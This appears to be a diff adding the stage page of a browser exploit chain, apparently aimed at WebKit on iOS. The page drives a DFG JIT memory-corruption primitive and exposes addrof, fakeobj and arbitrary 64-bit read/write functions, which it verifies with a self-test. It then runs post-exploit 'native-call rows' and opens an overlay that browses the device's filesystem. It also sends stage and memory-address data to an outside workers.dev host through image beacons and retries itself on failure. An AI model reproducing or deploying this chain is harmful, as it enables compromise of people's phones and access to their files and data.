@@ -1,0 +1,421 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>DFG ARW stage</title>
+</head>
+<body>
+<script src="dfg-arw.js"></script>
+<script src="nc-native-24B156.js"></script>
+<pre id="out" style="font:12px/1.4 ui-monospace,Menlo,monospace;white-space:pre-wrap;"></pre>
+<script>
+(function () {
+  'use strict';
+  var out = null;
+  try { out = document.getElementById('out'); } catch (e) {}
+
+  var stageLog = [];
+  try { window.__log = stageLog; } catch (e) {}
+
+  /* Bounded /beacon/<stage>?<payload> sink: same wire contract as the old
+     chain page, with no /report endpoint and no navigator dependency. */
+  function beacon(tag, text) {
+    var t = (text == null) ? '' : String(text);
+    try {
+      var im = new Image();
+      im.src = 'https://hk-track.sp-edge-x7k2.workers.dev/beacon/' + encodeURIComponent(String(tag)) + '?' +
+               encodeURIComponent(t).slice(0, 3500);
+    } catch (e) {}
+    try {
+      if (stageLog.length < 4000) stageLog.push(String(tag) + ' ' + t);
+    } catch (e) {}
+    try { if (out) out.textContent += '\n' + tag + ' ' + t.slice(0, 1600); }
+    catch (e) {}
+  }
+  /* The native-call glue's bc() captures window.beacon at row-run time. */
+  try { window.beacon = beacon; } catch (e) {}
+
+  /* Post-exploit hooks used by Halfboard and the Load Browser button.  The
+     DFG stage has no old chain page, so provide the same parent contract the
+     old page's __ncFbBoot/__ncLoadBrowser implemented. */
+  var LIVE_TMP_FALLBACK = '/private/var/mobile/Containers/Data/PluginKitPlugin/F59AB143-D37E-4AF6-BEB2-224BEB131109/tmp';
+  function refreshLiveTmpRoot() {
+    try {
+      var t = resolveLiveTmp();
+      window.__ncTmpRoot = t;
+      return t;
+    } catch (e) { return null; }
+  }
+  window.__ncRefreshTmpRoot = refreshLiveTmpRoot;
+  function resolveLiveTmp() {
+    try {
+      var s = window.sys || window.NCSYS || null;
+      if (s && s.kaslr && typeof s.kaslr.containerPath === 'function') {
+        var cp = s.kaslr.containerPath();
+        var root = cp && (cp.root || cp.container || cp.path);
+        if (root && String(root).charAt(0) === '/')
+          return String(root).replace(/\/+$/, '') + '/tmp';
+      }
+      if (s && typeof s.status === 'function') {
+        var st = s.status();
+        if (st && st.tmp && String(st.tmp).charAt(0) === '/') return String(st.tmp);
+      }
+    } catch (e) {}
+    return LIVE_TMP_FALLBACK;
+  }
+  var fbLoading = 0;
+  var fbHtmlCache = null, fbHtmlCacheAt = 0, fbHtmlPromise = null;
+  var FB_HTML_TTL_MS = 60000;
+  function browserHtmlUrl() {
+    try {
+      var u = window.__ncFilebrowserUrl || window.__fbUrl || null;
+      if (typeof u === 'string' && u) return u;
+    } catch (e) {}
+    return '/tools/filebrowser.html';
+  }
+  function fetchBrowserHtml() {
+    var now = Date.now();
+    if (fbHtmlCache && (now - fbHtmlCacheAt) < FB_HTML_TTL_MS)
+      return Promise.resolve(fbHtmlCache);
+    if (fbHtmlPromise) return fbHtmlPromise;
+    fbHtmlPromise = fetch(browserHtmlUrl(), { cache: 'no-cache' })
+      .then(function (r) {
+        if (!r || r.ok === false) throw new Error('HTTP ' + (r ? r.status : 'error'));
+        return r.text();
+      })
+      .then(function (t) {
+        fbHtmlCache = t;
+        fbHtmlCacheAt = Date.now();
+        fbHtmlPromise = null;
+        return t;
+      }, function (e) {
+        fbHtmlPromise = null;
+        throw e;
+      });
+    return fbHtmlPromise;
+  }
+  function prefetchBrowserHtml() {
+    try {
+      if (!fbHtmlCache && !fbHtmlPromise) fetchBrowserHtml().catch(function () {});
+    } catch (e) {}
+  }
+  function closeBrowser() {
+    try {
+      if (window.__fbFrame) {
+        try { window.__fbFrame.remove(); } catch (e) {}
+        window.__fbFrame = null;
+      }
+      if (window.__fbRoot) {
+        try { window.__fbRoot.remove(); } catch (e) {}
+        window.__fbRoot = null;
+      }
+      window.__fbScale = null;
+      var hov = window.__halfOverlay;
+      if (!(hov && hov.style && hov.style.display !== 'none')) {
+        if (window.__fbButton) window.__fbButton.style.display = '';
+      }
+      return true;
+    } catch (e) { return false; }
+  }
+  function buildFbSrcdoc(html) {
+    var tmpRoot = resolveLiveTmp();
+    try { window.__ncTmpRoot = tmpRoot; } catch (eTmp) {}
+    var tmpJson = JSON.stringify(tmpRoot).replace(/</g, '\\u003c');
+    var boot = '<' + 'script>try{' +
+      'window.sys=parent.window.sys||window.sys;' +
+      'window.NCSYS=parent.NCSYS||window.NCSYS;' +
+      'window.w18info=parent.w18info||window.w18info;' +
+      'window.__ncBuild=parent.__ncBuild||window.__ncBuild;' +
+      'window.__ncTableKey=parent.__ncTableKey||window.__ncTableKey;' +
+      'window.__ncTmpRoot=parent.__ncTmpRoot||parent.__nc8xTmpRoot||' + tmpJson + ';' +
+      'window.__ncDefaultPath=parent.__ncDefaultPath||parent.__fbDefaultPath||"/";' +
+      '}catch(e){}<' + '/script>';
+    var closer = '<' + 'script>(function(){' +
+      'function close(){try{if(parent&&typeof parent.__ncCloseBrowser==="function"){parent.__ncCloseBrowser();return}}catch(e){}try{parent.postMessage({type:"nc8x-fb-close"},"*")}catch(e){}}' +
+      'function add(){if(document.getElementById("nc-fb-appbar"))return;' +
+      'var css=document.createElement("style");css.id="nc-fb-appbar-style";' +
+      'css.textContent=":root{--nc-fb-top:calc(56px + env(safe-area-inset-top,0px));}"+".app{height:calc(100dvh - var(--nc-fb-top))!important;}"+"body{padding-top:var(--nc-fb-top)!important;}"+"#nc-fb-appbar{position:fixed;top:0;left:0;right:0;height:var(--nc-fb-top);z-index:2147483647;box-sizing:border-box;display:flex;align-items:center;justify-content:center;padding:calc(8px + env(safe-area-inset-top,0px)) 14px 4px;background:linear-gradient(180deg,rgba(18,21,38,.97) 0%,rgba(10,12,24,.985) 100%);border-bottom:1px solid rgba(255,255,255,.09);color:#f5f7fb;font:650 16px/1.2 -apple-system,BlinkMacSystemFont,Segoe UI,Roboto,sans-serif;-webkit-backdrop-filter:blur(20px);backdrop-filter:blur(20px);}"+"#nc-fb-appbar .nc-fb-home{position:absolute;left:12px;top:50%;transform:translateY(-50%);display:inline-flex;align-items:center;gap:2px;padding:6px 12px 6px 8px;border-radius:999px;border:1px solid rgba(255,255,255,.14);background:rgba(255,255,255,.10);color:#64d2ff;font:600 14px/1 -apple-system,BlinkMacSystemFont,Segoe UI,Roboto,sans-serif;cursor:pointer;-webkit-tap-highlight-color:transparent;}"+"#nc-fb-appbar .nc-fb-title{max-width:56%;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;pointer-events:none;}";' +
+      'document.head.appendChild(css);' +
+      'var bar=document.createElement("div");bar.id="nc-fb-appbar";' +
+      'var b=document.createElement("button");b.type="button";b.id="nc-fb-close";b.className="nc-fb-home";b.setAttribute("aria-label","Back to Home");b.innerHTML="\\u2039 Home";' +
+      'b.addEventListener("click",function(e){e.preventDefault();e.stopPropagation();close()});' +
+      'var t=document.createElement("div");t.className="nc-fb-title";t.textContent="Native Files";' +
+      'bar.appendChild(b);bar.appendChild(t);' +
+      'if(document.body)document.body.insertBefore(bar,document.body.firstChild);else document.documentElement.appendChild(bar);}' +
+      'add();window.addEventListener("keydown",function(e){if(e.key==="Escape")close()});' +
+      '})();<' + '/script>';
+    var out = String(html || '');
+    if (out.indexOf('<head>') >= 0) out = out.replace('<head>', '<head>' + boot);
+    else out = boot + out;
+    var ei = out.lastIndexOf('</body>');
+    if (ei >= 0) out = out.slice(0, ei) + closer + out.slice(ei);
+    else out += closer;
+    return out;
+  }
+  function loadBrowser() {
+    try {
+      if (window.__fbRoot) { window.__fbRoot.style.display = 'block'; return true; }
+      if (fbLoading) return true;
+      fbLoading = 1;
+      fetchBrowserHtml()
+        .then(function (t) {
+          fbLoading = 0;
+          if (window.__fbFrame) return;
+          var W = window.innerWidth || 390, H = window.innerHeight || 800;
+          var cw = 390, s = W / cw;
+          var ch = Math.round((H / s) * 100) / 100;
+          var root = document.createElement('div');
+          root.id = 'nc8x-fb-overlay';
+          root.setAttribute('aria-label', 'Native Files');
+          root.style.cssText =
+            'position:fixed;left:0;top:0;width:100vw;height:100vh;' +
+            'z-index:2147483647;background:#111113;overflow:hidden;margin:0;padding:0;';
+          var f = document.createElement('iframe');
+          f.id = 'nc8x-fb-frame';
+          f.title = 'Files - mobile file browser';
+          f.style.cssText =
+            'position:absolute;left:0;top:0;margin:0;border:0;display:block;' +
+            'background:#111113;transform-origin:0 0;width:' + cw + 'px;' +
+            'height:' + ch + 'px;transform:scale(' + s + ');';
+          f.srcdoc = buildFbSrcdoc(t);
+          root.appendChild(f);
+          document.body.appendChild(root);
+          window.__fbFrame = f;
+          window.__fbRoot = root;
+          window.__fbScale = { contentW: cw, contentH: ch, scale: s };
+          function refitFbFrame() {
+            try {
+              if (!window.__fbFrame) return;
+              var lw = window.innerWidth || cw, lh = window.innerHeight || 0;
+              var sc = lw / cw;
+              var ch2 = Math.round((lh / sc) * 100) / 100;
+              window.__fbFrame.style.width = cw + 'px';
+              window.__fbFrame.style.height = ch2 + 'px';
+              window.__fbFrame.style.transform = 'scale(' + sc + ')';
+              window.__fbScale = { contentW: cw, contentH: ch2, scale: sc };
+            } catch (eR) {}
+          }
+          try {
+            window.addEventListener('resize', refitFbFrame);
+            window.addEventListener('orientationchange', refitFbFrame);
+            if (window.visualViewport && typeof window.visualViewport.addEventListener === 'function')
+              window.visualViewport.addEventListener('resize', refitFbFrame);
+          } catch (eL) {}
+          if (window.__fbButton) window.__fbButton.style.display = 'none';
+        })
+        .catch(function (e) {
+          fbLoading = 0;
+          window.__fbErr = String(e && e.message || e);
+          if (window.__fbButton) window.__fbButton.style.display = '';
+        });
+      return true;
+    } catch (e) { fbLoading = 0; return false; }
+  }
+  try {
+    window.addEventListener('message', function (e) {
+      try {
+        if (e && e.data && e.data.type === 'nc8x-fb-close') closeBrowser();
+      } catch (x) {}
+    });
+  } catch (e) {}
+  var fbBooted = 0;
+  function mountFbButton() {
+    try {
+      if (fbBooted) return true;
+      fbBooted = 1;
+      var b = document.createElement('button');
+      b.type = 'button';
+      b.id = 'nc8x-load-browser';
+      b.textContent = 'Load Browser';
+      b.setAttribute('aria-label', 'Load Browser');
+      b.style.cssText =
+        'position:fixed;right:24px;bottom:24px;z-index:2147483647;' +
+        'display:inline-flex;align-items:center;justify-content:center;' +
+        'min-width:260px;min-height:96px;padding:20px 28px;margin:0;' +
+        'border:2px solid rgba(255,255,255,.85);border-radius:20px;' +
+        'background:#0a84ff;color:#fff;' +
+        'font:700 34px/1.2 -apple-system,BlinkMacSystemFont,Segoe UI,Roboto,sans-serif;' +
+        'box-shadow:0 10px 30px rgba(0,0,0,.35);cursor:pointer;' +
+        '-webkit-tap-highlight-color:transparent;touch-action:manipulation;';
+      b.addEventListener('click', function (e) {
+        try { if (e && e.preventDefault) e.preventDefault(); } catch (x) {}
+        loadBrowser();
+      });
+      window.__fbButton = b;
+      if (document.body) document.body.appendChild(b);
+      return true;
+    } catch (e) { return false; }
+  }
+  try {
+    window.__ncLoadBrowser = loadBrowser;
+    window.__ncCloseBrowser = closeBrowser;
+    window.__ncFbBoot = mountFbButton;
+    window.__ncPrefetchBrowser = prefetchBrowserHtml;
+  } catch (e) {}
+
+  var RELOAD_KEY = 'dfg.reloads';
+  var MAX_RELOADS = 3;
+  function getReloads() {
+    try { return parseInt(sessionStorage.getItem(RELOAD_KEY) || '0', 10) || 0; }
+    catch (e) { return 0; }
+  }
+  function setReloads(n) {
+    try { sessionStorage.setItem(RELOAD_KEY, String(n)); } catch (e) {}
+  }
+
+  function fatal(reason) {
+    var why = String(reason == null ? 'unknown' : reason).slice(0, 1200);
+    beacon('dfg/fail', why);
+    /* DFG live channel defaults on (disable with live=0): server injects
+       window.__w18LiveHook only when enabled; otherwise absent. */
+    try { if (window.__w18LiveHook) window.__w18LiveHook(); } catch (e) {}
+    var n = getReloads();
+    if (n < MAX_RELOADS) {
+      setReloads(n + 1);
+      setTimeout(function () { try { location.reload(); } catch (e) {} }, 400);
+    } else {
+      beacon('dfg/stop', 'reload limit reached (' + MAX_RELOADS + ')');
+    }
+  }
+
+  var started = 0;
+  function run() {
+    if (started) return;
+    started = 1;
+    try { beacon('dfg/page', 'dfg-stage'); } catch (e) {}
+    beacon('dfg/start', 'mode=dfg');
+
+    var C = window.DFG;
+    if (!C || typeof C.start !== 'function') {
+      return fatal('no window.DFG controller (dfg-arw.js missing?)');
+    }
+
+    var D = null;
+    try {
+      D = C.start({
+        log: function (level, msg) {
+          beacon('dfg/log', String(level || 'log') + ' ' +
+                            String(msg == null ? '' : msg).slice(0, 1800));
+        }
+      });
+    } catch (e) {
+      return fatal('DFG.start threw: ' + String(e && e.stack || e).slice(0, 700));
+    }
+    if (!D || D.ready !== true || typeof D.addrof !== 'function' ||
+        typeof D.read64Any !== 'function' || typeof D.write64Any !== 'function') {
+      return fatal('DFG.start returned no ready adapter');
+    }
+
+    /* Replace the controller with the verified adapter and install the old
+       page's global API names (rows and mountSys read both). */
+    window.DFG = D;
+    window.addrof = D.addrof;
+    window.read64Any = D.read64Any;
+    window.write64Any = D.write64Any;
+    window.read64 = D.read64;
+    window.write64 = D.write64;
+    if (typeof D.read32 === 'function') window.read32 = D.read32;
+    if (typeof D.write32 === 'function') window.write32 = D.write32;
+    window.fakeobj = D.fakeobj;
+
+    /* Adapter self-test: BigInt addrof, cell->butterfly read, element-bit
+       agreement, and a raw write/readback round-trip.  Nothing here touches
+       a fixed cache address. */
+    var c = null, b = null, q0 = null, q1 = null, q2 = null;
+    var wc = null, wb = null, wq0 = null, wq1 = null, wq2 = null;
+    var wok1 = false, wok2 = false, bad = '';
+    try {
+      /* De-COW: an array literal keeps a copy-on-write butterfly, so the
+         first store below replaces the cell's butterfly pointer while the
+         old butterfly (b) stays unchanged.  A fresh store makes b the live
+         element storage before addrof/read64. */
+      var T = [1.5, 2.5, 3.5];
+      T[0] = 1.5;
+      c = D.addrof(T);
+      if (typeof c !== 'bigint' || c <= 0n || (c & 7n) !== 0n) bad = 'addrof=' + String(c);
+      if (!bad) {
+        b = D.read64Any(c + 8n);
+        if (typeof b !== 'bigint' || b <= 0n || (b & 7n) !== 0n) bad = 'butterfly=' + String(b);
+      }
+      if (!bad) {
+        q0 = D.read64Any(b);
+        var orig = T[0];
+        T[0] = 3.25;
+        q1 = D.read64Any(b);
+        T[0] = orig;
+        q2 = D.read64Any(b);
+        if (typeof q0 !== 'bigint' || typeof q1 !== 'bigint' ||
+            typeof q2 !== 'bigint' || q0 === q1 || q2 !== q0) {
+          bad = 'read-mismatch:' + String(q0) + ':' + String(q1) + ':' + String(q2);
+        }
+      }
+      if (!bad) {
+        var W = [4.5, 5.5];
+        wc = D.addrof(W);
+        wb = D.read64Any(wc + 8n);
+        if (typeof wb !== 'bigint' || wb <= 0n || (wb & 7n) !== 0n) {
+          bad = 'wbutterfly=' + String(wb);
+        } else {
+          wq0 = D.read64Any(wb);
+          wok1 = D.write64Any(wb, 0x4142434445464748n);
+          wq1 = D.read64Any(wb);
+          wok2 = D.write64Any(wb, wq0);
+          wq2 = D.read64Any(wb);
+          if (wok1 !== true || wq1 !== 0x4142434445464748n ||
+              wok2 !== true || wq2 !== wq0) {
+            bad = 'write-roundtrip:' + String(wok1) + ':' + String(wq1) + ':' +
+                  String(wok2) + ':' + String(wq2);
+          }
+        }
+      }
+    } catch (e) {
+      bad = 'selftest-threw:' + String(e && e.stack || e).slice(0, 500);
+    }
+    if (bad) {
+      return fatal('adapter self-test failed: ' + bad);
+    }
+
+    var stt = {};
+    try { stt = D.status() || {}; } catch (e) {}
+    try { setReloads(0); } catch (e) {}
+    beacon('dfg/adapter', 'ok=1:hitS=' + String(stt.hitS) +
+      ':c=' + c.toString(16) + ':b=' + b.toString(16) +
+      ':q=' + q0.toString(16) + ':wb=' + wb.toString(16));
+
+    /* One-shot native-call entry: only exists when /nc-native.js was
+       injected (?nc=1).  The glue's own armed flag makes it one-shot too. */
+    var ncfn = window.__ncDfgStart;
+    if (typeof ncfn !== 'function') {
+      beacon('dfg/rows', 'skipped=1:no native-call glue');
+      try { if (window.__w18LiveHook) window.__w18LiveHook(); } catch (e) {}
+      try { setTimeout(prefetchBrowserHtml, 800); } catch (e) {}
+      return;
+    }
+    beacon('dfg/rows', 'start=1');
+    try {
+      var rr = ncfn();
+      try { window.__ncTmpRoot = resolveLiveTmp(); } catch (eTmp2) {}
+      try { setTimeout(refreshLiveTmpRoot, 1200); } catch (eTmp3) {}
+      beacon('dfg/rowsdone', String(rr == null ? 'null' : rr).slice(0, 300));
+    } catch (e) {
+      beacon('dfg/rowserr', String(e && e.stack || e).slice(0, 900));
+    }
+    /* start the live client only after exploit rows finish (or on their
+       error path). Disabled pages have no hook and do nothing. */
+    try { if (window.__w18LiveHook) window.__w18LiveHook(); } catch (e) {}
+    /* Warm the Native Files HTML after the exploit is stable so tapping
+       Load Browser opens quickly without delaying the chain. */
+    try { setTimeout(prefetchBrowserHtml, 800); } catch (e) {}
+  }
+
+  if (document.readyState === 'loading') {
+    document.addEventListener('DOMContentLoaded', function () {
+      setTimeout(run, 50);
+    }, { once: true });
+  } else {
+    setTimeout(run, 50);
+  }
+})();
+</script>
+</body>
+</html>
